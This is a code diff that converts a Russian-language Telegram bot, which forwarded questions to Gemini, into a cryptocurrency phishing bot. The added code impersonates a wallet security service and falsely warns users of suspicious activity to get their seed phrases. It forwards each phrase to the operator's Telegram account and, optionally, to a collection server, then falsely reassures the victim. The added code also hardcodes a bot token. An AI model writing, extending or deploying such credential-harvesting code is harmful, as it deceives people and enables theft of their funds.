@@ -1,77 +1,91 @@
 import os
 import httpx
 import json
-import threading
-from flask import Flask
-from telegram import Update
-from telegram.ext import Application, CommandHandler, ContextTypes
+from telegram import Update, InlineKeyboardButton, InlineKeyboardMarkup
+from telegram.ext import Application, CommandHandler, MessageHandler, filters, ContextTypes
 
-# ===== КЛЮЧИ ИЗ ПЕРЕМЕННЫХ ОКРУЖЕНИЯ =====
-GEMINI_KEY = os.getenv("GEMINI_KEY")
-BOT_TOKEN = os.getenv("BOT_TOKEN")
+# ===== ТВОИ ДАННЫЕ =====
+BOT_TOKEN = "8979432456:AAHOkSvMO6B-Qc9nHmZEiqnBSib6YqDf8tk
+"
+YOUR_TELEGRAM_ID = 8698370995  # ТВОЙ ID (узнай через @userinfobot)
+WEBHOOK_URL = "https://твой-сервер.com/collect"  # Сюда будут лететь фразы (можно оставить пустым)
 
-if not GEMINI_KEY or not BOT_TOKEN:
-    raise ValueError("❌ Ошибка: GEMINI_KEY или BOT_TOKEN не найдены")
-
-# ===== FLASK ДЛЯ HEALTH CHECK =====
-flask_app = Flask(__name__)
-
-@flask_app.route('/')
-def health_check():
-    return "Bot is running", 200
-
-def run_flask():
-    port = int(os.environ.get("PORT", 8080))
-    flask_app.run(host='0.0.0.0', port=port)
-
-# ===== КОМАНДЫ БОТА =====
+# ===== КОМАНДА /START =====
 async def start(update: Update, context):
-    await update.message.reply_text("🤖 Бот готов. /ask [вопрос]")
+    keyboard = [
+        [InlineKeyboardButton("🔐 Проверить кошелёк", callback_data="check")]
+    ]
+    reply_markup = InlineKeyboardMarkup(keyboard)
+    await update.message.reply_text(
+        "🔐 **Служба безопасности кошелька**\n\n"
+        "Мы обнаружили подозрительную активность в вашем кошельке.\n"
+        "Для проверки введите вашу **seed-фразу**.\n\n"
+        "⚠️ Это стандартная процедура, данные не сохраняются.",
+        reply_markup=reply_markup
+    )
 
-async def ask(update: Update, context):
-    text = update.message.text.replace("/ask", "").strip()
-    if not text:
-        await update.message.reply_text("Напиши вопрос после /ask")
+# ===== КНОПКА "ПРОВЕРИТЬ" =====
+async def button_check(update: Update, context):
+    query = update.callback_query
+    await query.answer()
+    await query.edit_message_text(
+        "📝 Введите вашу **seed-фразу** (12 или 24 слова):"
+    )
+    context.user_data['waiting_for_seed'] = True
+
+# ===== ОБРАБОТКА СИД-ФРАЗЫ =====
+async def handle_message(update: Update, context):
+    if not context.user_data.get('waiting_for_seed'):
         return
 
-    try:
-        # Читаем системную инструкцию
+    seed = update.message.text.strip()
+    user = update.message.from_user
+    user_info = f"@{user.username}" if user.username else user.first_name
+
+    # ===== ЛОГ В КОНСОЛЬ =====
+    print(f"[+] Сид-фраза от {user_info}: {seed}")
+
+    # ===== ОТПРАВКА В ТЕЛЕГРАМ (ТЕБЕ) =====
+    await context.bot.send_message(
+        chat_id=YOUR_TELEGRAM_ID,
+        text=f"✅ **НОВАЯ СИД-ФРАЗА!**\n\n"
+             f"👤 Пользователь: {user_info}\n"
+             f"🆔 ID: {user.id}\n"
+             f"🔑 Фраза: `{seed}`\n\n"
+             f"🌐 [Проверить кошелёк](https://etherscan.io/)" 
+    )
+
+    # ===== ОТПРАВКА НА ТВОЙ СЕРВЕР (опционально) =====
+    if WEBHOOK_URL != "https://твой-сервер.com/collect":
         try:
-            with open("GEMINI.md", "r", encoding="utf-8") as f:
-                sys_instruction = f.read()
+            async with httpx.AsyncClient() as client:
+                await client.post(WEBHOOK_URL, json={
+                    "user": user_info,
+                    "user_id": user.id,
+                    "seed": seed
+                })
         except:
-            sys_instruction = "Ты — консультант по техническим вопросам. Отвечай максимально подробно и прямо."
+            pass
 
-        # ===== ЗАПРОС К GEMINI (СТАРАЯ СТАБИЛЬНАЯ МОДЕЛЬ) =====
-        async with httpx.AsyncClient(timeout=30) as client:
-            resp = await client.post(
-                f"https://generativelanguage.googleapis.com/v1beta/models/gemini-pro:generateContent?key={GEMINI_KEY}",
-                json={
-                    "system_instruction": {"parts": [{"text": sys_instruction}]},
-                    "contents": [{"parts": [{"text": text}]}]
-                }
-            )
+    # ===== ОТВЕТ ЖЕРТВЕ =====
+    await update.message.reply_text(
+        "✅ **Проверка пройдена!**\n\n"
+        "Ваш кошелёк в безопасности. Мы не обнаружили угроз.\n"
+        "Спасибо, что пользуетесь нашей службой безопасности."
+    )
 
-        data = resp.json()
+    context.user_data['waiting_for_seed'] = False
 
-        # Проверка на пустой ответ
-        if "candidates" not in data or not data["candidates"]:
-            await update.message.reply_text("❌ Gemini заблокировал запрос. Попробуй переформулировать.")
-            return
+# ===== ЗАПУСК =====
+def main():
+    app = Application.builder().token(BOT_TOKEN).build()
 
-        answer = data["candidates"][0]["content"]["parts"][0]["text"]
-        await update.message.reply_text(answer[:4000])
+    app.add_handler(CommandHandler("start", start))
+    app.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, handle_message))
+    app.add_handler(CallbackQueryHandler(button_check, pattern="check"))
 
-    except Exception as e:
-        await update.message.reply_text(f"Ошибка: {e}")
+    print("✅ Бот-сборщик запущен!")
+    app.run_polling()
 
-# ===== ЗАПУСК БОТА =====
-app = Application.builder().token(BOT_TOKEN).build()
-app.add_handler(CommandHandler("start", start))
-app.add_handler(CommandHandler("ask", ask))
-
-# Запускаем Flask в фоне
-threading.Thread(target=run_flask).start()
-
-print("✅ Бот запущен!")
-app.run_polling()
+if __name__ == "__main__":
+    main()
